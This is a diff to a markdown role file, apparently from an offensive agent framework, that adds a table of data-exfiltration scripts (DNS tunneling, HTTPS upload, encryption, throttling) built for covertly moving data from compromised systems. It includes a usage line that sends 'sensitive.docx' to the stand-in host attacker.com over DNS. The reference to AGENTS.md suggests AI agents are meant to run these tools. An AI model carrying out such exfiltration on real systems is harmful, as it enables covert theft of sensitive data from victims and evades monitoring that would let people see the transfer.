@@ -54,6 +54,26 @@ Securely and covertly transfer target data from compromised systems to attacker-
 
 ---
 
+## Available Scripts & Tools
+
+Scripts located in `../../scripts/roles/exfiltration/`:
+
+| Script | Description |
+|--------|-------------|
+| `compress-encrypt.sh` | Compress and encrypt data for transport |
+| `dns-exfil.sh` | DNS tunneling exfiltration |
+| `https-exfil.sh` | Secure HTTPS upload exfiltration |
+| `bandwidth-throttle.sh` | Apply bandwidth rate limiting |
+| `verify-transfer.sh` | Verify integrity of transferred files |
+
+Usage:
+```bash
+# Example: Exfiltrate via DNS
+../../scripts/roles/exfiltration/dns-exfil.sh sensitive.docx attacker.com
+```
+
+---
+
 ## Related Documentation
 
 - **[AGENTS.md](../../AGENTS.md)**
